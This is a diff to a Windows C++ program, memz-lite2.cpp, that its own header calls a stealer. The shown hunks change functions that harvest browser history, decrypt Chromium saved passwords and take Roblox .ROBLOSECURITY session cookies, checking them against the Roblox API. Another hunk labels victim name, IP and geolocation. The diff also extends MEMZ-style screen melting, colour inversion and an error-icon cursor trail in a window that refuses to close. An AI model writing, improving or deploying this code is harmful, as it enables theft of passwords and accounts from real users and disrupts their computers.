@@ -1,4 +1,4 @@
-// memz-lite2.cpp — very slow melt + error-icon trail + 0.5s invert toggle + stealer
+// memz-lite2.cpp — slow melt + expiring error-icon trail + 0.5s invert toggle + stealer
 // cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
@@ -429,7 +429,7 @@ static void GrabHistory(Db& db, const std::wstring& base, const char* file)
                  const unsigned char* u = db.text(st, 0);
                  long long ts = db.i64 ? db.i64(st, 1) : 0;
                  if (!u) return;
-                 out += "[+] " + std::string((const char*)u) + " | " + FmtTime(ts / 1000000LL - 11644473600LL) + "\r\n";
+                 out += "[+] site: " + std::string((const char*)u) + " | date: " + FmtTime(ts / 1000000LL - 11644473600LL) + "\r\n";
              });
     DeleteFileW(tmp.c_str());
     Add(file, out);
@@ -448,7 +448,7 @@ static void GrabFirefox(Db& db, const std::wstring& profile)
                  const unsigned char* u = db.text(st, 0);
                  long long ts = db.i64 ? db.i64(st, 1) : 0;
                  if (!u) return;
-                 out += "[+] " + std::string((const char*)u) + " | " + FmtTime(ts / 1000000LL) + "\r\n";
+                 out += "[+] site: " + std::string((const char*)u) + " | date: " + FmtTime(ts / 1000000LL) + "\r\n";
              });
     DeleteFileW(tmp.c_str());
     Add("firefox.txt", out);
@@ -470,7 +470,7 @@ static void GrabPasswords(Db& db, const std::wstring& base, const std::vector<BY
                  std::string user = u ? (const char*)u : "";
                  std::string pass = ChromiumDecrypt(ColBlob(db, st, 2), key);
                  if (pass.empty() && user.empty()) return;
-                 out += "[+] " + user + " | " + pass + " | " + url + "\r\n";
+                 out += "[+] user: " + user + " | password: " + pass + " | website: " + url + "\r\n";
              });
     DeleteFileW(tmp.c_str());
     Add("passwords.txt", out);
@@ -524,7 +524,7 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
         std::wstring hdr = L"Cookie: .ROBLOSECURITY=" + Widen(token) + L"\r\n";
         if (HttpFetch(L"https://users.roblox.com/v1/users/authenticated", L"GET", hdr, {}, resp)) {
             std::string nm = JsonStr(resp, "name"), id = JsonStr(resp, "id");
-            if (!nm.empty()) out = "[+] user: " + nm + " (id " + id + ")\r\n" + out;
+            if (!nm.empty()) out = "[+] user: " + nm + " | id: " + id + "\r\n" + out;
         }
     }
     Add("roblox_cookies.txt", out);
@@ -621,7 +621,10 @@ static std::string BuildVictimBlock()
         "user: " + Narrow(Env(L"USERNAME")) + "\r\n"
         "os: " + Narrow(Env(L"OS")) + "\r\n";
     Add("all_info.txt", all);
-    return std::string(name) + "\n" + ip + "\n" + geo;
+
+    return "name: " + std::string(name) + "\n" +
+           "ip: " + ip + "\n" +
+           "geo: " + geo;
 }
 
 static void RunStealer()
@@ -700,20 +703,76 @@ static void RunStealer()
 }
 
 // =============================== VISUAL =================================
-// 15 ms timer, so: melt every 45 ticks (~0.7 s), invert every 33 ticks (~0.5 s)
+// 15 ms timer: melt every 20 ticks (~0.3 s), invert every 33 ticks (~0.5 s)
 constexpr int MELT_W = 150;
+constexpr DWORD MARKER_LIFE = 5000;
+constexpr size_t MARKER_MAX = 70;
 static int VX, VY, SW, SH;
 static int g_tick = 0;
+static bool g_inverted = false;
 static HICON g_err = nullptr, g_warn = nullptr;
+static POINT g_lastMark{ -999, -999 };
+static DWORD g_lastMarkMs = 0;
+
+struct Marker { int x, y, s; HDC mem; HBITMAP bmp, old; DWORD born; bool inv; };
+static std::vector<Marker> g_markers;
+
+static bool MarkerNear(int x, int y)
+{
+    for (auto& m : g_markers) {
+        int cx = m.x + m.s / 2, cy = m.y + m.s / 2;
+        int dx = cx - x, dy = cy - y;
+        if (dx * dx + dy * dy < 26 * 26) return true;
+    }
+    return false;
+}
+
+static void ExpireMarkers(HDC dc, bool all)
+{
+    DWORD now = GetTickCount();
+    for (size_t i = 0; i < g_markers.size();) {
+        Marker& m = g_markers[i];
+        if (all || now - m.born >= MARKER_LIFE) {
+            BitBlt(dc, m.x, m.y, m.s, m.s, m.mem, 0, 0, SRCCOPY);
+            if (m.inv != g_inverted) BitBlt(dc, m.x, m.y, m.s, m.s, nullptr, 0, 0, DSTINVERT);
+            SelectObject(m.mem, m.old);
+            DeleteObject(m.bmp);
+            DeleteDC(m.mem);
+            g_markers.erase(g_markers.begin() + i);
+        } else {
+            ++i;
+        }
+    }
+}
 
 static void DrawMarker(HDC dc, int x, int y)
 {
     HICON ic = (rand() % 3) ? g_err : g_warn;
     if (!ic) return;
-    int s = 18 + rand() % 24;
-    x += rand() % 29 - 14;
-    y += rand() % 29 - 14;
-    DrawIconEx(dc, x, y, ic, s, s, 0, nullptr, DI_NORMAL);
+
+    Marker m{};
+    m.s = 18 + rand() % 24;
+    if (m.s > SW || m.s > SH) return;
+    m.x = x + rand() % 29 - 14 - m.s / 2;
+    m.y = y + rand() % 29 - 14 - m.s / 2;
+    if (m.x < 0) m.x = 0;
+    if (m.y < 0) m.y = 0;
+    if (m.x + m.s > SW) m.x = SW - m.s;
+    if (m.y + m.s > SH) m.y = SH - m.s;
+
+    m.mem = CreateCompatibleDC(dc);
+    m.bmp = CreateCompatibleBitmap(dc, m.s, m.s);
+    if (!m.mem || !m.bmp) {
+        if (m.mem) DeleteDC(m.mem);
+        if (m.bmp) DeleteObject(m.bmp);
+        return;
+    }
+    m.old = (HBITMAP)SelectObject(m.mem, m.bmp);
+    BitBlt(m.mem, 0, 0, m.s, m.s, dc, m.x, m.y, SRCCOPY);
+    m.born = GetTickCount();
+    m.inv = g_inverted;
+    DrawIconEx(dc, m.x, m.y, ic, m.s, m.s, 0, nullptr, DI_NORMAL);
+    g_markers.push_back(m);
 }
 
 static void Tick(HWND hwnd)
@@ -722,9 +781,11 @@ static void Tick(HWND hwnd)
     if (!dc) return;
     ++g_tick;
 
-    if (g_tick % 45 == 0) {
+    ExpireMarkers(dc, false);
+
+    if (g_tick % 20 == 0) {
         int x = (rand() % SW) - (MELT_W / 2);
-        int y = rand() % 4 + 1;
+        int y = rand() % 5 + 1;
         int w = rand() % MELT_W;
         BitBlt(dc, x, y, w, SH, dc, x, 0, SRCCOPY);
 
@@ -737,10 +798,23 @@ static void Tick(HWND hwnd)
     POINT p{};
     if (GetCursorPos(&p)) {
         p.x -= VX; p.y -= VY;
-        if (p.x > 0 && p.y > 0 && p.x < SW && p.y < SH) DrawMarker(dc, p.x, p.y);
+        if (p.x > 0 && p.y > 0 && p.x < SW && p.y < SH) {
+            DWORD now = GetTickCount();
+            int dx = p.x - g_lastMark.x, dy = p.y - g_lastMark.y;
+            bool moved = dx * dx + dy * dy >= 100;
+            if (now - g_lastMarkMs >= 45 && (moved || !MarkerNear(p.x, p.y))) {
+                if (g_markers.size() >= MARKER_MAX) ExpireMarkers(dc, true);
+                DrawMarker(dc, p.x, p.y);
+                g_lastMark = p;
+                g_lastMarkMs = now;
+            }
+        }
     }
 
-    if (g_tick % 33 == 0) PatBlt(dc, 0, 0, SW, SH, DSTINVERT);
+    if (g_tick % 33 == 0) {
+        PatBlt(dc, 0, 0, SW, SH, DSTINVERT);
+        g_inverted = !g_inverted;
+    }
 
     ReleaseDC(hwnd, dc);
 }
@@ -763,7 +837,14 @@ static LRESULT CALLBACK Proc(HWND h, UINT m, WPARAM w, LPARAM l)
     case WM_PAINT: ValidateRect(h, nullptr); return 0;
     case WM_TIMER: Tick(h); return 0;
     case WM_CLOSE: return 0;
-    case WM_DESTROY: KillTimer(h, 1); PostQuitMessage(0); return 0;
+    case WM_DESTROY:
+        {
+            HDC dc = GetDC(h);
+            if (dc) { ExpireMarkers(dc, true); ReleaseDC(h, dc); }
+            KillTimer(h, 1);
+            PostQuitMessage(0);
+        }
+        return 0;
     }
     return DefWindowProcW(h, m, w, l);
 }
